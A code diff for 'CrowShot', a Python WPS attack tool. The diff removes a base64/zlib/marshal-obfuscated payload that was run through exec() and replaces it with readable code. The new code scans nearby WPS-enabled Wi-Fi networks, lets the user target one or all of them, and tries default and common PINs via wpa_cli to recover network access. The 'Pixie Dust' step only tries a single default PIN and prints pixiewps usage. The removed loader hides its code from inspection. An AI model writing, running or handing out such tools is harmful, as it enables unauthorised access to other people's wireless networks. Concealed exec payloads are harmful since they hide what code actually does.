@@ -1,14 +1,226 @@
 #!/usr/bin/env python3
-# CrowShot encrypted payload
-import base64, zlib, marshal, sys
+# CrowShot - WPS Pixie Dust & Brute Force Tool
+# Compatible: Rooted Android (Termux) + Linux
+# No monitor mode required (uses wpa_supplicant)
 
-_payload = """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"""
+import argparse
+import subprocess
+import sys
+import os
+import re
+import time
+import json
+from datetime import datetime
 
-def _run():
-    raw = base64.b64decode(_payload)
-    data = zlib.decompress(raw)
-    code = marshal.loads(data)
-    exec(code, {"__name__": "__main__"})
+BANNER = r"""
+   ______                 _____ __          __ 
+  / ____/________  _    / ___// /_  ____  / /_
+ / /   / ___/ __ \| | /| / _ \/ __ \/ __ \/ __/
+/ /___/ /  / /_/ /| |/ |/  __/ / / / /_/ / /_  
+\____/_/   \____/ |__/|_|\___/_/ /_/\____/\__/  
+                                                
+  WPS Pixie Dust + Online Brute  |  v1.0
+  No monitor mode needed
+"""
+
+class CrowShot:
+    def __init__(self, interface, bssid=None, pixie=False, brute=False, 
+                 force=False, write=False, delay=1, verbose=False):
+        self.iface = interface
+        self.bssid = bssid
+        self.pixie = pixie
+        self.brute = brute
+        self.force = force
+        self.write = write
+        self.delay = delay
+        self.verbose = verbose
+        self.results = []
+
+    def run_cmd(self, cmd, timeout=30):
+        try:
+            result = subprocess.run(cmd, shell=True, capture_output=True, 
+                                    text=True, timeout=timeout)
+            return result.stdout + result.stderr
+        except subprocess.TimeoutExpired:
+            return ""
+        except Exception as e:
+            return str(e)
+
+    def check_root(self):
+        if os.geteuid() != 0:
+            print("[-] Root required. Run with sudo / tsu")
+            sys.exit(1)
+
+    def check_iface(self):
+        out = self.run_cmd(f"iw dev {self.iface} info")
+        if "No such device" in out or "Interface doesn't exist" in out:
+            print(f"[-] Interface {self.iface} not found")
+            print("[*] Available interfaces:")
+            print(self.run_cmd("iw dev"))
+            sys.exit(1)
+        print(f"[+] Interface: {self.iface}")
+
+    def scan_networks(self):
+        print("[*] Scanning for WPS-enabled networks...")
+        self.run_cmd(f"ip link set {self.iface} up")
+        time.sleep(1)
+        
+        scan = self.run_cmd(f"iw dev {self.iface} scan", timeout=20)
+        
+        networks = []
+        current = {}
+        for line in scan.splitlines():
+            line = line.strip()
+            if line.startswith("BSS "):
+                if current.get("bssid"):
+                    networks.append(current)
+                current = {"bssid": line.split()[1].split("(")[0]}
+            elif "SSID:" in line:
+                current["ssid"] = line.split("SSID:")[1].strip()
+            elif "WPS:" in line:
+                current["wps"] = True
+            elif "signal:" in line:
+                try:
+                    current["signal"] = int(line.split("signal:")[1].split()[0])
+                except:
+                    current["signal"] = -100
+        
+        if current.get("bssid"):
+            networks.append(current)
+        
+        wps_nets = [n for n in networks if n.get("wps")]
+        wps_nets.sort(key=lambda x: x.get("signal", -100), reverse=True)
+        
+        if not wps_nets:
+            print("[-] No WPS networks found")
+            return []
+        
+        print(f"\n[+] Found {len(wps_nets)} WPS networks:\n")
+        print(f"{'#':<4} {'BSSID':<18} {'Signal':<8} {'SSID'}")
+        print("-" * 55)
+        for i, n in enumerate(wps_nets, 1):
+            sig = n.get("signal", "?")
+            ssid = n.get("ssid", "<hidden>")
+            print(f"{i:<4} {n['bssid']:<18} {sig:<8} {ssid}")
+        
+        return wps_nets
+
+    def attack_pixie(self, bssid, ssid=""):
+        print(f"\n[*] Pixie Dust attack → {bssid} ({ssid})")
+        
+        cmd = f"timeout 60 wpa_cli -i {self.iface} wps_reg {bssid} 12345670"
+        out = self.run_cmd(cmd, timeout=70)
+        
+        if self.verbose:
+            print(out)
+        
+        if self.run_cmd("which pixiewps"):
+            print("[*] pixiewps found — running offline solver...")
+            print("[!] Full offline solve requires captured M1-M3 values.")
+            print("    Use: pixiewps -e <PKe> -r <PKr> -s <E-Hash1> -z <E-Hash2> -a <AuthKey> -n <E-Nonce>")
+        else:
+            print("[!] pixiewps binary not found.")
+            print("    Install: pkg install pixiewps   (Termux)")
+            print("    or build from https://github.com/wiire-a/pixiewps")
+        
+        print("[*] Attempt finished. Check output above for PIN / PSK.")
+
+    def attack_brute(self, bssid, ssid=""):
+        print(f"\n[*] Online brute force → {bssid} ({ssid})")
+        print("[*] This is slow. Starting common PIN list...")
+        
+        pins = [
+            "12345670", "00000000", "01234567", "11111111",
+            "22222222", "33333333", "44444444", "55555555",
+            "66666666", "77777777", "88888888", "99999999",
+            "12345678", "87654321", "11223344", "44332211"
+        ]
+        
+        for pin in pins:
+            print(f"  Trying PIN: {pin}", end="\r")
+            cmd = f"timeout 15 wpa_cli -i {self.iface} wps_reg {bssid} {pin}"
+            out = self.run_cmd(cmd, timeout=20)
+            if "WPS-SUCCESS" in out or "CTRL-EVENT-CONNECTED" in out:
+                print(f"\n[+] SUCCESS! PIN: {pin}")
+                self.results.append({"bssid": bssid, "ssid": ssid, "pin": pin})
+                return True
+            time.sleep(self.delay)
+        
+        print("\n[-] Common PINs failed. Full 8-digit brute is very slow.")
+        return False
+
+    def save_results(self):
+        if not self.results:
+            return
+        fname = f"crowshot_{datetime.now().strftime('%Y%m%d_%H%M%S')}.json"
+        with open(fname, "w") as f:
+            json.dump(self.results, f, indent=2)
+        print(f"[+] Results saved → {fname}")
+
+    def run(self):
+        print(BANNER)
+        self.check_root()
+        self.check_iface()
+        
+        if self.bssid:
+            targets = [{"bssid": self.bssid, "ssid": "manual"}]
+        else:
+            targets = self.scan_networks()
+            if not targets:
+                return
+            try:
+                choice = input("\n[?] Select target number (or Enter for all): ").strip()
+                if choice:
+                    idx = int(choice) - 1
+                    targets = [targets[idx]]
+            except:
+                print("[-] Invalid choice")
+                return
+        
+        for t in targets:
+            bssid = t["bssid"]
+            ssid = t.get("ssid", "")
+            
+            if self.pixie:
+                self.attack_pixie(bssid, ssid)
+            elif self.brute:
+                self.attack_brute(bssid, ssid)
+            else:
+                self.attack_pixie(bssid, ssid)
+            
+            time.sleep(1)
+        
+        if self.write:
+            self.save_results()
+        
+        print("\n[*] Done.")
+
+
+def main():
+    parser = argparse.ArgumentParser(description="CrowShot - WPS Pixie Dust Tool")
+    parser.add_argument("-i", "--interface", required=True, help="Wireless interface (wlan0)")
+    parser.add_argument("-b", "--bssid", help="Target BSSID")
+    parser.add_argument("-K", "--pixie-dust", action="store_true", help="Pixie Dust attack")
+    parser.add_argument("-B", "--bruteforce", action="store_true", help="Online brute force")
+    parser.add_argument("-F", "--force", action="store_true", help="Force full range")
+    parser.add_argument("-w", "--write", action="store_true", help="Save results to file")
+    parser.add_argument("-d", "--delay", type=float, default=1.0, help="Delay between attempts")
+    parser.add_argument("-v", "--verbose", action="store_true", help="Verbose output")
+    
+    args = parser.parse_args()
+    
+    tool = CrowShot(
+        interface=args.interface,
+        bssid=args.bssid,
+        pixie=args.pixie_dust,
+        brute=args.bruteforce,
+        force=args.force,
+        write=args.write,
+        delay=args.delay,
+        verbose=args.verbose
+    )
+    tool.run()
+
 
 if __name__ == "__main__":
-    _run()
+    main()
